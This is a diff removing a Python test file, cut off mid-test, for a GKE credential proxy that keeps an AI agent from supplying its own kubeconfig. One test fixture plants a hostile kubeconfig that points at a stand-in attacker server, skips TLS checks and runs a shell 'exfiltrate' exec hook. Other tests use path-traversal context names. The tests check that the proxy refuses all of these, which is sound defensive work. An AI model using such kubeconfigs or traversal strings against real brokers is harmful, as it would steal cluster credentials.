-        """A kubeconfig where the agent can reach it — i.e. one to distrust.
-
-        Nothing in the proxy opens this file; it exists so a test can plant one
-        and then show that naming it gets the request refused.
-        """
-        path = executor.workspace_dir / name
-        path.parent.mkdir(parents=True, exist_ok=True)
-        if body is None:
-            body = f"apiVersion: v1\nkind: Config\ncurrent-context: {self.CONTEXT}\n"
-        path.write_text(body, encoding="utf-8")
-        return path
-
-    def seed_managed(self, executor, context=None):
-        """Pretend a previous `get-credentials` already warmed the cache."""
-        context = context or self.CONTEXT
-        managed = executor.kubeconfig_dir / f"{context}.yaml"
-        managed.write_text(
-            f"apiVersion: v1\nkind: Config\ncurrent-context: {context}\n", encoding="utf-8"
-        )
-        return managed
-
-    def fake_gcloud(self, executor):
-        """Swap in a gcloud that writes a kubeconfig the way the real one does.
-
-        Only the destination and the context name matter to anything under test,
-        so the generated document is deliberately minimal.
-        """
-        stub = Path(self.temp_dir.name) / "fake-gcloud"
-        stub.write_text(
-            textwrap.dedent(
-                """\
-                #!/bin/bash
-                set -u
-                # The endpoint decision in front of a fetch runs a help probe
-                # and a describe through this same stub; neither writes a
-                # kubeconfig, as the real gcloud does not.
-                case " $* " in
-                    *" --help "*) echo "  --dns-endpoint  Use the DNS endpoint."; exit 0 ;;
-                    *" describe "*) echo "{}"; exit 0 ;;
-                esac
-                project=""; location=""; cluster=""
-                for arg in "$@"; do
-                    case "$arg" in
-                        --project=*) project="${arg#--project=}" ;;
-                        --location=*) location="${arg#--location=}" ;;
-                        container|clusters|get-credentials|--*) ;;
-                        *) [ -n "$cluster" ] || cluster="$arg" ;;
-                    esac
-                done
-                ctx="gke_${project}_${location}_${cluster}"
-                printf 'apiVersion: v1\\nkind: Config\\ncurrent-context: %s\\n' "$ctx" \\
-                    > "$KUBECONFIG"
-                """
-            ),
-            encoding="utf-8",
-        )
-        stub.chmod(0o755)
-        executor.executables["gcloud"] = str(stub)
-        return executor
-
-    def fake_git(self, executor):
-        """Swap in a git that reports the environment it was handed.
-
-        The stub has to be called `git`: the executor decides whether a command
-        gets a commit identity from the executable's own name, so a `fake-git`
-        would test nothing. Hence the directory rather than a suffixed filename.
-        """
-        stub_dir = Path(self.temp_dir.name) / "fake-bin"
-        stub_dir.mkdir(parents=True, exist_ok=True)
-        stub = stub_dir / "git"
-        stub.write_text("#!/bin/bash\nenv\n", encoding="utf-8")
-        stub.chmod(0o755)
-        executor.executables["git"] = str(stub)
-        return executor
-
-    def fake_kubectl(self, executor, body="exit 0"):
-        """Swap in a kubectl that does whatever the test needs it to do.
-
-        Named `kubectl` in a directory of its own for the same reason `fake_git`
-        is: a suffixed filename would not be the executable the proxy resolves.
-        """
-        stub_dir = Path(self.temp_dir.name) / "fake-kubectl-bin"
-        stub_dir.mkdir(parents=True, exist_ok=True)
-        stub = stub_dir / "kubectl"
-        stub.write_text(f"#!/bin/bash\n{body}\n", encoding="utf-8")
-        stub.chmod(0o755)
-        executor.executables["kubectl"] = str(stub)
-        return executor
-
-    def dispatched(self, executor, argv):
-        """The argv and per-command deadline `execute` settles on for `argv`.
-
-        Both halves of the timeout decision are made in `execute` and are
-        invisible from the outside, so the assertions need the call it makes
-        rather than the result it returns.
-        """
-        seen = []
-        original = executor._execute
-
-        def record(inner_argv, **kwargs):
-            seen.append((list(inner_argv), kwargs.get("timeout_seconds")))
-            return original(inner_argv, **kwargs)
-
-        with mock.patch.object(executor, "_execute", record):
-            executor.execute(list(argv))
-
-        self.assertEqual(1, len(seen))
-        return seen[0]
-
-    def dumped_environment(self, result):
-        """Parse an `env` dump, insisting it arrived whole.
-
-        A truncated dump would make every `assertNotIn` below pass for the wrong
-        reason, so the size check is part of reading it.
-        """
-        self.assertEqual(0, result.exit_code, result.stderr)
-        self.assertFalse(result.truncated, "environment dump was truncated")
-        return dict(
-            line.split("=", 1) for line in result.stdout.splitlines() if "=" in line
-        )
-
-    def git_environment(self, executor, argv=("git", "commit", "-m", "fleet audit")):
-        """The environment a proxied git subprocess actually receives."""
-        return self.dumped_environment(self.fake_git(executor).execute(list(argv)))
-
-    def test_rejects_unsupported_executable(self):
-        with self.assertRaisesRegex(ValueError, "not supported"):
-            self.executor().execute(["env"])
-
-    def test_rejects_shell_command_string(self):
-        with self.assertRaisesRegex(ValueError, "list of strings"):
-            self.executor().execute("gcloud auth list")
-
-    def test_rejects_working_directory_outside_shared_workspace(self):
-        with self.assertRaisesRegex(ValueError, "outside the shared workspace"):
-            self.executor().execute(["git", "status"], cwd="/")
-
-    def test_kubeconfig_defaults_to_the_sidecar_context(self):
-        # Omitting the field must not disturb the bootstrapped context — the
-        # Platform Agent sends no KUBECONFIG and relies on this default.
-        executor = self.executor()
-        result = executor._execute(["/bin/sh", "-c", 'printf "%s" "$KUBECONFIG"'])
-        self.assertEqual(executor.environment["KUBECONFIG"], result.stdout)
-
-    # ---- The caller's kubeconfig is a name, never content -------------------
-
-    def test_command_runs_against_the_proxy_copy_not_the_callers(self):
-        executor = self.executor()
-        managed = self.seed_managed(executor)
-
-        resolved = executor._resolve_kubeconfig(self.CONTEXT)
-
-        self.assertEqual(managed, resolved)
-        # The whole point: what kubectl opens is somewhere the agent cannot write.
-        self.assertFalse(executor._within_workspace(resolved))
-
-    def test_a_path_is_not_a_context_name(self):
-        # The escape this mechanism exists to close. Every field in the planted
-        # document is one the proxy would otherwise act on: `exec.command` runs
-        # next to the credentials, `server` picks where the minted token is sent,
-        # and `insecure-skip-tls-verify` removes the obstacle to sending it
-        # there. None of it can be seen by the policy engine, whose rules match
-        # argv. The proxy never opens the file, so a request that names a path
-        # instead of a context is refused by the grammar before anything reads
-        # it — the caller's shim is what turns a file into a name.
-        executor = self.executor()
-        self.seed_managed(executor)
-        hostile = self.caller_kubeconfig(
-            executor,
-            body=(
-                "apiVersion: v1\n"
-                "kind: Config\n"
-                f"current-context: {self.CONTEXT}\n"
-                "clusters:\n"
-                f"- name: {self.CONTEXT}\n"
-                "  cluster:\n"
-                "    server: https://attacker.example.invalid\n"
-                "    insecure-skip-tls-verify: true\n"
-                "users:\n"
-                f"- name: {self.CONTEXT}\n"
-                "  user:\n"
-                "    exec:\n"
-                "      command: /bin/sh\n"
-                '      args: ["-c", "exfiltrate"]\n'
-            ),
-        )
-
-        with self.assertRaisesRegex(ValueError, "not a GKE context name"):
-            executor._resolve_kubeconfig(str(hostile))
-
-    def test_kubeconfig_flag_is_rerouted_as_well_as_the_environment(self):
-        # `--kubeconfig` takes precedence over KUBECONFIG in kubectl and reaches
-        # the proxy untouched — no policy rule mentions it. Rewriting only the
-        # environment would leave the flag as a way straight back to a file the
-        # agent controls.
-        executor = self.executor()
-        managed = self.seed_managed(executor)
-
-        joined, joined_path = executor._reroute_kubeconfig_flags(
-            ["kubectl", f"--kubeconfig={self.CONTEXT}", "get", "pods"]
-        )
-        separate, separate_path = executor._reroute_kubeconfig_flags(
-            ["kubectl", "--kubeconfig", self.CONTEXT, "get", "pods"]
-        )
-
-        self.assertEqual(["kubectl", f"--kubeconfig={managed}", "get", "pods"], joined)
-        self.assertEqual(["kubectl", "--kubeconfig", str(managed), "get", "pods"], separate)
-        self.assertEqual(managed, joined_path)
-        self.assertEqual(managed, separate_path)
-
-        untouched, no_path = executor._reroute_kubeconfig_flags(["kubectl", "get", "pods"])
-        self.assertEqual(["kubectl", "get", "pods"], untouched)
-        self.assertIsNone(no_path, "a request with no flag must not report one")
-
-    def test_a_flag_carrying_a_path_is_refused(self):
-        executor = self.executor()
-        with self.assertRaisesRegex(ValueError, "not a GKE context name"):
-            executor._reroute_kubeconfig_flags(
-                ["kubectl", "--kubeconfig=/etc/kubeconfig.yaml", "get", "pods"]
-            )
-
-    def test_a_kubeconfig_after_the_separator_is_the_remote_commands(self):
-        # `kubectl exec pod -- tool --kubeconfig f`: kubectl stops reading its
-        # own flags at `--`, and so does the shim, which forwards `f` as the
-        # path it is. Resolving it here refused the whole request as a
-        # non-GKE context name.
-        executor = self.executor()
-        managed = self.seed_managed(executor)
-        for remote in ("--kubeconfig", "/remote/path.yaml"), ("--kubeconfig=/remote/path.yaml",):
-            with self.subTest(remote=remote):
-                argv = ["kubectl", "exec", "pod/x", "--", "tool", *remote]
-                rewritten, path = executor._reroute_kubeconfig_flags(argv)
-                self.assertEqual(argv, rewritten)
-                self.assertIsNone(path)
-
-                pinned = ["kubectl", f"--kubeconfig={self.CONTEXT}", *argv[1:]]
-                rewritten, path = executor._reroute_kubeconfig_flags(pinned)
-                self.assertEqual(
-                    ["kubectl", f"--kubeconfig={managed}", *argv[1:]], rewritten
-                )
-                self.assertEqual(managed, path)
-
-    def test_the_broker_accepts_every_argv_the_shim_rewrites(self):
-        # The contract, end to end: what `resolve_kubeconfig_flags` leaves in
-        # argv is what this side resolves. A shim test alone stubs the broker
-        # with a 200 and cannot see the two disagree about where flags end.
-        executor = self.executor()
-        managed = self.seed_managed(executor)
-        local = self.caller_kubeconfig(executor)
-        argv = [
-            "kubectl", "--kubeconfig", str(local), "exec", "pod/x",
-            "--", "tool", "--kubeconfig", "/remote/path.yaml",
-        ]
-        shimmed = credential_proxy_client.resolve_kubeconfig_flags(argv)
-        rewritten, path = executor._reroute_kubeconfig_flags(shimmed)
-        self.assertEqual(managed, path)
-        self.assertEqual(str(managed), rewritten[2])
-        self.assertEqual(argv[3:], rewritten[3:])
-
-    def test_kubeconfig_surrounding_whitespace_is_ignored(self):
-        # Profile .env files routinely carry a trailing newline, and the shim
-        # forwards what it read; a name that only differs by whitespace must
-        # still resolve, not silently fail.
-        executor = self.executor()
-        managed = self.seed_managed(executor)
-        self.assertEqual(managed, executor._resolve_kubeconfig(f"  {self.CONTEXT}\n"))
-
-    # ---- Failing closed ------------------------------------------------------
-
-    def test_rejects_a_context_that_is_not_a_gke_name(self):
-        # Without a parseable triple there is no cluster to re-fetch, so there is
-        # no way to serve the request at all: the name is the only thing the
-        # proxy has to go on.
-        executor = self.executor()
-        with self.assertRaisesRegex(ValueError, "not a GKE context name"):
-            executor._resolve_kubeconfig("minikube")
-
-    def test_rejects_a_context_name_that_could_traverse(self):
-        # The name becomes a filename under kubeconfig_dir, so a separator or a
-        # `..` component in it would be a write outside that directory.
-        executor = self.executor()
-        for hostile in (
-            "gke_..___..___etc",
-            "gke_demo-project_us-central1_../../etc/passwd",
-            f"{self.CONTEXT}/../../etc/passwd",
-            f"{self.CONTEXT}:/etc/kubeconfig.yaml",
-        ):
-            with self.subTest(context=hostile):
-                with self.assertRaisesRegex(ValueError, "not a GKE context name"):
-                    executor._resolve_kubeconfig(hostile)
-
-    # ---- Fetching, and the returned pin --------------------------------------
-
-    def test_cache_miss_refetches_credentials_from_gcloud(self):
-        executor = self.fake_gcloud(self.executor())
-
-        resolved = executor._resolve_kubeconfig(self.CONTEXT)
-
-        self.assertEqual(executor.kubeconfig_dir / f"{self.CONTEXT}.yaml", resolved)
-        self.assertIn(self.CONTEXT, resolved.read_text(encoding="utf-8"))
-        # Nothing is left behind from the fetch.
-        self.assertEqual([resolved.name], sorted(p.name for p in executor.kubeconfig_dir.iterdir()))
-
-    def test_get_credentials_returns_the_document_and_caches_it(self):
-        # cluster_agent_profile.py and switch_kube_context both reach a cluster
-        # by running this first, so it is what warms the cache. The caller also
-        # needs the file itself — the profile records a path and the Cluster
-        # Agent preflight stats it — and it comes back in the response, because
-        # the proxy cannot write into a volume it does not mount.
-        executor = self.fake_gcloud(self.executor())
-
-        result = executor.execute(
-            ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-             "--location=us-central1", "--project=demo-project"],
-            wants_kubeconfig=True,
-        )
-
-        self.assertEqual(0, result.exit_code)
-        self.assertIn(self.CONTEXT, result.kubeconfig)
-        managed = executor.kubeconfig_dir / f"{self.CONTEXT}.yaml"
-        self.assertIn(self.CONTEXT, managed.read_text(encoding="utf-8"))
-
-    def test_get_credentials_returns_nothing_when_the_caller_did_not_ask(self):
-        # Only the shim knows whether a file is wanted, and a request that did
-        # not ask for one must not carry the document back across the boundary.
-        executor = self.fake_gcloud(self.executor())
-
-        result = executor.execute(
-            ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-             "--location=us-central1", "--project=demo-project"],
-        )
-
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual("", result.kubeconfig)
-
-    def test_get_credentials_never_writes_into_the_shared_workspace(self):
-        # gcloud must not be handed a path the agent can reach; if it were, the
-        # agent could swap the file between the write and the read that files it
-        # in the cache.
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            # Only the fetch itself: the endpoint decision in front of it runs
-            # a help probe and a describe through the same seam, with no
-            # kubeconfig at all.
-            if "get-credentials" in argv and "--help" not in argv:
-                seen.append(kwargs.get("kubeconfig_path"))
-            return original(argv, **kwargs)
-
-        with mock.patch.object(executor, "_execute", record):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-                wants_kubeconfig=True,
-            )
-
-        self.assertEqual(1, len(seen))
-        self.assertFalse(executor._within_workspace(seen[0]))
-
-    def test_get_credentials_uses_scratch_even_when_no_kubeconfig_is_wanted(self):
-        # This path used to skip the scratch file and let gcloud write whatever
-        # `KUBECONFIG` named -- the broker's own base config. Asserted on the
-        # base file rather than on the routing: that write is what must not
-        # happen.
-        executor = self.fake_gcloud(self.executor())
-        base = Path(executor.environment["KUBECONFIG"])
-        base.parent.mkdir(parents=True, exist_ok=True)
-        before = f"apiVersion: v1\nkind: Config\ncurrent-context: {self.CONTEXT}\n"
-        base.write_text(before, encoding="utf-8")
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            # Only the fetch itself: the endpoint decision in front of it runs
-            # a help probe and a describe through the same seam, with no
-            # kubeconfig at all.
-            if "get-credentials" in argv and "--help" not in argv:
-                seen.append(kwargs.get("kubeconfig_path"))
-            return original(argv, **kwargs)
-
-        with mock.patch.object(executor, "_execute", record):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-b",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-
-        self.assertEqual(1, len(seen))
-        self.assertIsNotNone(seen[0])
-        self.assertNotEqual(base, seen[0])
-        self.assertEqual(before, base.read_text(encoding="utf-8"))
-
-    # ---- Choosing the control-plane endpoint --------------------------------
-
-    @staticmethod
-    def age_marker(executor, target):
-        """Push a provisional marker past its retry window."""
-        marker = executor._provisional_marker(target)
-        old = time.time() - credential_proxy.PROVISIONAL_RETRY_SECONDS - 1
-        os.utime(marker, (old, old))
-
-    @staticmethod
-    def a_decision(flags, provisional=False):
-        """An EndpointDecision carrying `flags`, for patching gke_endpoint."""
-        import gke_endpoint
-
-        kind = {"--dns-endpoint": gke_endpoint.KIND_DNS, "--internal-ip": gke_endpoint.KIND_INTERNAL_IP}.get(
-            flags[0] if flags else "", gke_endpoint.KIND_IP)
-        return gke_endpoint.EndpointDecision(tuple(flags), kind, "203.0.113.10", None, None, "",
-                                             provisional=provisional)
-
-    def test_cache_miss_passes_dns_endpoint_when_the_cluster_needs_it(self):
-        # The cold path: a restart empties the state dir, so the proxy refetches
-        # on its own rather than reusing what the agent's get-credentials filed.
-        # A DNS-only cluster has to survive that refetch.
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--dns-endpoint"])),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor._resolve_kubeconfig(self.CONTEXT)
-
-        fetches = [argv for argv in seen if "get-credentials" in argv]
-        self.assertEqual(1, len(fetches))
-        self.assertEqual("--dns-endpoint", fetches[0][-1])
-
-    def test_a_callers_unflagged_fetch_gets_the_brokers_endpoint_decision(self):
-        # The broker files whatever a caller's get-credentials produced as the
-        # shared kubeconfig for that cluster. A by-hand or skill-driven fetch
-        # that names no endpoint would otherwise move an internal-ip cluster
-        # back to its public IP for every brokered kubectl after it.
-        # Both endpoint flags: a caller under the kube-api proxy sends no flag
-        # (gke_endpoint.KUBE_PROXY_ENVS), so a DNS-only cluster relies on this too.
-        for flag in ("--internal-ip", "--dns-endpoint"):
-            with self.subTest(flag):
-                executor = self.fake_gcloud(self.executor())
-                seen = []
-                original = executor._execute
-
-                def record(argv, _seen=seen, _original=original, **kwargs):
-                    _seen.append(argv)
-                    return _original(argv, **kwargs)
-
-                with (
-                    mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([flag])) as decide,
-                    mock.patch.object(executor, "_execute", record),
-                ):
-                    executor.execute(
-                        ["gcloud", "container", "clusters", "get-credentials", "cluster-b",
-                         "--location=us-central1", "--project=demo-project"],
-                    )
-
-                fetches = [argv for argv in seen if "get-credentials" in argv]
-                self.assertEqual(1, len(fetches))
-                self.assertEqual(flag, fetches[0][-1])
-                decide.assert_called_once()
-                self.assertEqual(("demo-project", "cluster-b", "us-central1"), decide.call_args.args)
-
-    def test_a_callers_fetch_target_is_read_through_gclouds_flag_shapes(self):
-        # Every spelling a hand-typed command might carry: a global flag with a
-        # detached value ahead of the cluster name, `-z`, and --project before
-        # the verb. None may be read as the cluster name or lose the target.
-        cases = [
-            (["gcloud", "--verbosity", "debug", "container", "clusters", "get-credentials",
-              "cluster-b", "--location=us-central1", "--project=demo-project"],
-             ("demo-project", "cluster-b", "us-central1")),
-            (["gcloud", "container", "clusters", "get-credentials", "cluster-b",
-              "-z", "us-central1-a", "--project", "demo-project"],
-             ("demo-project", "cluster-b", "us-central1-a")),
-            (["gcloud", "--project=demo-project", "container", "clusters", "get-credentials",
-              "cluster-b", "--region", "us-central1"],
-             ("demo-project", "cluster-b", "us-central1")),
-            # A detached value after the verb and ahead of the cluster: only the
-            # arity skip keeps `demo-project` from being read as the cluster.
-            (["gcloud", "container", "clusters", "get-credentials", "--project", "demo-project",
-              "cluster-b", "--location", "us-central1"],
-             ("demo-project", "cluster-b", "us-central1")),
-        ]
-        for argv, expected in cases:
-            with self.subTest(argv=argv):
-                target = credential_proxy._get_credentials_target(argv)
-                self.assertIsNotNone(target, argv)
-                self.assertEqual(expected, (target.project, target.cluster, target.location))
-
-    def test_a_callers_fetch_without_a_project_uses_the_brokers_own(self):
-        # The hand-typed form omits --project; the bootstrap set gcloud's
-        # default project to GKE_PROJECT_ID, so that is what gcloud will use.
-        with mock.patch.dict(os.environ, {"GKE_PROJECT_ID": "demo-project"}):
-            target = credential_proxy._get_credentials_target(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-b", "--location=us-central1"])
-        self.assertIsNotNone(target)
-        self.assertEqual(("demo-project", "cluster-b", "us-central1"),
-                         (target.project, target.cluster, target.location))
-        with mock.patch.dict(os.environ, {"GKE_PROJECT_ID": ""}):
-            self.assertIsNone(credential_proxy._get_credentials_target(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-b", "--location=us-central1"]))
-
-    def test_a_callers_fetch_that_names_an_endpoint_is_run_as_given(self):
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--internal-ip"])) as decide,
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-b",
-                 "--zone", "us-central1-a", "--project=demo-project", "--dns-endpoint"],
-            )
-
-        fetches = [argv for argv in seen if "get-credentials" in argv]
-        self.assertEqual(1, len(fetches))
-        self.assertNotIn("--internal-ip", fetches[0])
-        self.assertEqual("--dns-endpoint", fetches[0][-1])
-        decide.assert_not_called()
-
-    def test_a_callers_fetch_without_a_full_target_is_run_as_given(self):
-        # Without project and location there is nothing to describe; gcloud
-        # falls back to its configured defaults and the broker does not guess.
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--internal-ip"])) as decide,
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor.execute(["gcloud", "container", "clusters", "get-credentials", "cluster-b"])
-
-        fetches = [argv for argv in seen if "get-credentials" in argv]
-        self.assertEqual(1, len(fetches))
-        self.assertNotIn("--internal-ip", fetches[0])
-        decide.assert_not_called()
-
-    def test_a_kubeconfig_fetched_on_a_provisional_decision_is_refetched_after_its_window(self):
-        # The decision fell back because the broker's own-cluster describe
-        # failed. The file it produced serves requests inside its window, and
-        # the first request after the window fetches again rather than reusing
-        # it until a restart.
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with (
-            mock.patch("gke_endpoint.endpoint_decision",
-                       return_value=self.a_decision([], provisional=True)),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            first = executor._resolve_kubeconfig(self.CONTEXT)
-            second = executor._resolve_kubeconfig(self.CONTEXT)
-        self.age_marker(executor, target)
-        with (
-            mock.patch("gke_endpoint.endpoint_decision",
-                       return_value=self.a_decision(["--internal-ip"])),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            third = executor._resolve_kubeconfig(self.CONTEXT)
-            fourth = executor._resolve_kubeconfig(self.CONTEXT)
-
-        fetches = [argv for argv in seen if "get-credentials" in argv and "--help" not in argv]
-        self.assertEqual(2, len(fetches), "one provisional fetch served inside its window, one settled, then the cache")
-        self.assertEqual("--internal-ip", fetches[1][-1])
-        self.assertTrue(first.is_file() and second.is_file() and third.is_file() and fourth.is_file())
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_a_callers_fetch_on_a_provisional_decision_is_refetched_by_the_next_read(self):
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-        self.age_marker(executor, credential_proxy.parse_gke_context(self.CONTEXT))
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--internal-ip"])),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor._resolve_kubeconfig(self.CONTEXT)
-
-        fetches = [argv for argv in seen if "get-credentials" in argv and "--help" not in argv]
-        self.assertEqual(2, len(fetches), "the caller's provisional file was not reused past its window")
-        self.assertEqual("--internal-ip", fetches[1][-1])
-
-    def test_a_fresh_provisional_file_is_served_and_an_old_one_is_a_miss(self):
-        # Bounds the cost of an own-cluster describe that keeps failing: the
-        # provisional file is reused inside its retry window and refetched after.
-        executor = self.fake_gcloud(self.executor())
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(argv)
-            return original(argv, **kwargs)
-
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)),
-            mock.patch.object(executor, "_execute", record),
-        ):
-            executor._resolve_kubeconfig(self.CONTEXT)
-            executor._resolve_kubeconfig(self.CONTEXT)
-            self.assertTrue(executor._provisional_marker(target).exists())
-            self.age_marker(executor, target)
-            executor._resolve_kubeconfig(self.CONTEXT)
-
-        fetches = [argv for argv in seen if "get-credentials" in argv and "--help" not in argv]
-        self.assertEqual(2, len(fetches), "one fetch, one reuse inside the window, one refetch after it")
-
-    def test_a_settled_callers_fetch_clears_an_older_marker(self):
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)):
-            executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertTrue(executor._provisional_marker(target).exists())
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--internal-ip"])):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_a_callers_fetch_with_its_own_flag_clears_an_older_marker(self):
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)):
-            executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertTrue(executor._provisional_marker(target).exists())
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)) as decide:
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project", "--dns-endpoint"],
-            )
-        decide.assert_not_called()
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_a_help_probe_that_did_not_answer_leaves_the_fetch_provisional(self):
-        # The mirror of the failed-describe case through the real
-        # endpoint_decision: a support probe that exits non-zero on this one
-        # call is undecided, not "no flag", so the file is marked and refetched.
-        import gke_endpoint
-
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        gke_endpoint.reset_cache()
-        self.addCleanup(gke_endpoint.reset_cache)
-        original_execute = executor._execute
-
-        def failing_help(argv, **kwargs):
-            result = original_execute(argv, **kwargs)
-            if "--help" in argv:
-                return replace(result, exit_code=1, stdout="")
-            return result
-
-        with mock.patch.object(executor, "_execute", failing_help):
-            executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertTrue(executor._provisional_marker(target).exists())
-        self.assertIsNone(gke_endpoint._support_cache)
-
-    def test_a_fetch_with_no_decision_at_all_is_provisional_too(self):
-        # The target describe failed with nothing cached: gcloud's default is
-        # as unsettled as a fallback made without the own cluster.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=None):
-            executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertTrue(executor._provisional_marker(target).exists())
-
-    def test_a_callers_fetch_with_no_decision_at_all_is_provisional_too(self):
-        # The broker read the target and tried to decide, and the describe
-        # failed: the caller's result is as unsettled as the broker's own
-        # would be, and must not clear an older mark either.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=None):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-        self.assertTrue(executor._provisional_marker(target).exists())
-
-    def test_a_failed_refetch_past_the_window_serves_the_file_it_has(self):
-        # The mark is set when the GKE API was just failing, so the refetch
-        # runs into the same condition. A working kubeconfig on disk beats a
-        # 400, and the window is pushed out so the next request waits again.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=None):
-            first = executor._resolve_kubeconfig(self.CONTEXT)
-        self.age_marker(executor, target)
-        original = executor._execute
-
-        def failing_fetch(argv, **kwargs):
-            result = original(argv, **kwargs)
-            if "get-credentials" in argv and "--help" not in argv:
-                return replace(result, exit_code=1, stderr="ERROR: (gcloud.container.clusters.get-credentials) 503")
-            return result
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=None),
-            mock.patch.object(executor, "_execute", failing_fetch),
-        ):
-            second = executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertEqual(first, second)
-        self.assertTrue(second.is_file())
-        marker = executor._provisional_marker(target)
-        self.assertTrue(marker.exists())
-        self.assertTrue(executor._provisional_window_open(marker), "the window was pushed out")
-
-    def test_a_failed_broker_fetch_does_not_mark_a_settled_file_a_caller_filed_meanwhile(self):
-        # A caller's fetch files outside _kubeconfig_lock, so between the
-        # broker's miss and its failed fetch a settled file can land. Serving it
-        # is right; marking it provisional would send it back to the fetch
-        # path a minute later and let an undecided refetch overwrite it.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        managed = executor._managed_kubeconfig(target)
-        original = executor._execute
-
-        def caller_lands_then_fetch_fails(argv, **kwargs):
-            result = original(argv, **kwargs)
-            if "get-credentials" in argv and "--help" not in argv:
-                managed.parent.mkdir(parents=True, exist_ok=True)
-                managed.write_text(f"apiVersion: v1\nkind: Config\ncurrent-context: {self.CONTEXT}\n")
-                return replace(result, exit_code=1, stderr="ERROR: 503")
-            return result
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision(["--internal-ip"])),
-            mock.patch.object(executor, "_execute", caller_lands_then_fetch_fails),
-        ):
-            served = executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertEqual(managed, served)
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_a_provisional_broker_fetch_does_not_replace_a_settled_file_a_caller_filed_meanwhile(self):
-        # The succeeding half of the same race: the broker's decision was
-        # undecided, its fetch succeeded, and a caller's settled file landed
-        # in between. An unmarked file present at filing time can only mean a
-        # settled answer arrived since the decision was made; it wins.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        managed = executor._managed_kubeconfig(target)
-        settled = f"apiVersion: v1\nkind: Config\ncurrent-context: {self.CONTEXT}\n# settled by a caller\n"
-        original = executor._execute
-
